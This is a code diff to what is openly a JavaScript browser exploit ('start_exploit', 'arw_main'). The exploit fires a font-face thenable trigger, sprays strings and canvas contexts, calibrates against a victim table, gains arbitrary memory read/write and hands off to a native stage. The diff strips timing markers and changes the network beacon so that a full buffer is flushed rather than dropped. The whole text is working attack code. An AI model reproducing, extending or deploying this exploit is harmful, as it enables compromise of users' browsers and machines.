@@ -649,7 +649,6 @@ function make_face_carrier(id) {
 }
 
 function init_fontface() {
-  mark_time('arw: init_fontface start');
   for (let pg = 0; pg < STREAM_PAIR_COUNT; pg++) {
     const canvas = document.createElement('canvas');
     canvas.width = 0;
@@ -714,7 +713,6 @@ function init_fontface() {
     get: function () {
       if (then_getter_fired || terminal) return undefined;
       then_getter_fired = true;
-      mark_time('arw: then getter fired');
       const then_face = this;
       try {
         style_element.parentNode.removeChild(style_element);
@@ -735,7 +733,6 @@ function init_fontface() {
         carrier_contexts[t].save();
         carrier_contexts[t].lineWidth = 2;
       }
-      mark_time('arw: face+string spray built');
 
       return function (resolve, reject) {
         if (then_job_executed || terminal) {
@@ -837,7 +834,6 @@ function init_fontface() {
             'MIX_DONE',
             `strings=${spray_strings.length}|copies=${STREAM_PAIR_COUNT}|order=S,D|thenJob=1|stages=12|stringBase=0x${hex64(early_plans.string.alloc_base)}|dashBase=0x${hex64(early_plans.dash.alloc_base)}`,
           );
-        mark_time('arw: then job (winner+plan) done');
         try {
           if (typeof resolve === 'function') resolve(then_face);
           else early_error = early_error || 'THENABLE_NO_RESOLVE';
@@ -1074,7 +1070,6 @@ function drop_calibration_client() {
 
 function run_calibration() {
   if (terminal) return;
-  mark_time('arw: calibration start');
   if (!controls_valid()) {
     verdict('INVALID_CONTROL_PRE_CAL', 'fail');
     return;
@@ -1113,7 +1108,6 @@ function run_calibration() {
   }
   beacon('CAL_TARGET', 'page0=0x' + hex64(page0) + '|slot=0|table=0x' + hex64(T0));
   if (!add_with(0, 'CAL_ADD', T0)) return;
-  mark_time('arw: calibration add done');
   const post_strings = snapshot_strings(),
     sd = string_delta(pre_strings.snap, post_strings),
     sh = sd.hits;
@@ -1123,7 +1117,6 @@ function run_calibration() {
     return;
   }
   if (!drop_calibration_client()) return;
-  mark_time('arw: calibration client dropped');
 
   const direct = scan_contexts('CAL_POST', 'second');
   let branch = '';
@@ -1176,12 +1169,10 @@ function run_calibration() {
     verdict('EARLY_PLAN_GEOMETRY_DRIFT|branch=' + branch, 'fail');
     return;
   }
-  mark_time('arw: calibration branch resolved');
   beacon(
     'SPLIT_TARGET',
     `branch=${branch}|calIndex=${idx}|chunk=0x${hex64(victim_table - (victim_table % CHUNK_SIZE))}|packedProperties=0x${hex64(plan.packed_properties)}|packedSource=0x${hex64(plan.packed_source)}|allocBase=0x${hex64(plan.alloc_base)}|graphBase=0x${hex64(plan.bases[0])}|postChecks=72`,
   );
-  mark_time('arw: calibration done');
   run_preplaced_graph(idx, plan);
 }
 
@@ -1236,7 +1227,6 @@ function target_from(fs) {
 function scan() {
   if (scan_started || terminal) return;
   scan_started = true;
-  mark_time('arw: scan start');
   beacon(
     'SCAN_ENTER',
     `resolved=${resolved}|then=${then_getter_fired}|thenJob=${then_job_executed}|faceSpray=${carrier_fill}|strings=${spray_strings.length}|copies=${STREAM_PAIR_COUNT}|stages=${stage_strings.length}`,
@@ -1299,7 +1289,6 @@ function scan() {
       '|dashIdx=' +
       early_dash_index,
   );
-  mark_time('arw: winner verified');
   setTimeout(run_calibration, 25);
 }
 
@@ -1316,7 +1305,6 @@ function run_preplaced_graph(idx, plan) {
     verdict('INVALID_SPLIT_BASELINE|idx=' + idx, 'fail');
     return;
   }
-  mark_time('arw: graph start');
   const properties_context = carrier_contexts[idx + 4];
   const source_context = carrier_contexts[idx + 5];
   const carrier_snapshot = snapshot_carrier();
@@ -1580,7 +1568,6 @@ function run_preplaced_graph(idx, plan) {
     verdict('PACKED_MARKER_MISMATCH|expected=' + hex_bytes(marker_expected) + '|read=' + hex_bytes(decoded_3), 'fail');
     return;
   }
-  mark_time('arw: self-read done, handoff -> native');
   boot_native_stage({
     backing: backing,
     weak_face: weak_face,
@@ -1595,11 +1582,13 @@ function run_preplaced_graph(idx, plan) {
 
 //#region Entry
 function beacon(tag, data) {
-  __perf_counters.beaconEvents++;
   // On-screen step mirror (runs regardless of the network buffer state / PROBE_SEND).
   if (typeof screen_step === 'function') screen_step(tag, data);
 
-  if (beacon_count >= BEACON_CAPACITY) return;
+  // Ring full: drain it to the network in one batch and keep buffering, rather
+  // than dropping telemetry. Lets the hot path buffer instead of flushing every
+  // step (see probePost in boot.fast.js) without ever losing a beacon.
+  if (beacon_count >= BEACON_CAPACITY) flush_beacons();
 
   const index = beacon_count;
   beacon_client_seq++;
@@ -1668,7 +1657,6 @@ function check_environment() {
 function start_exploit() {
   if (started) return;
   started = true;
-  mark_time('arw: start_exploit entered');
 
   beacon('LOAD_ENTER', 'arm=trigger');
 
@@ -1708,11 +1696,9 @@ function start_exploit() {
 async function arw_main() {
   if (!check_environment()) return userland_done;
   if (!init_fontface()) return userland_done;
-  mark_time('arw: fontface prepared');
 
   logger.info('trigger armed');
   setTimeout(start_exploit, 16);
-  mark_time('arw: trigger armed');
 
   return userland_done;
 }
